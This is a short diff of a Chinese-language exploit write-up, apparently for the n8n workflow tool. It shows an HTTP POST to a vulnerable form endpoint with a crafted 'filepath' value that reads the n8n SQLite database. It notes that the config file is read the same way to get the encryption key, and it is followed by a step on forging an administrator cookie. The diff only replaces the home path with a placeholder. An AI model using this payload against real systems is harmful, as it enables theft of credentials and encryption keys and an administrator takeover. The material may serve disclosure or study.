@@ -61,10 +61,10 @@ Content-Type: application/json
 POST /form/vulnerable-form HTTP/1.1
 Content-Type: application/json
 
-{"data":{},"files":{"file1":{"filepath":"/home/node/.n8n/database.sqlite","originalFilename":"t","mimetype":"application/octet-stream","size":1}}}
+{"data":{},"files":{"file1":{"filepath":"<WORKDIR>/.n8n/database.sqlite","originalFilename":"t","mimetype":"application/octet-stream","size":1}}}
 ```
 
-同样读取 `/home/node/.n8n/config` 获取加密密钥。
+同样读取 `<WORKDIR>/.n8n/config` 获取加密密钥。
 
 **Step 3 — 伪造管理员 Cookie**:
 
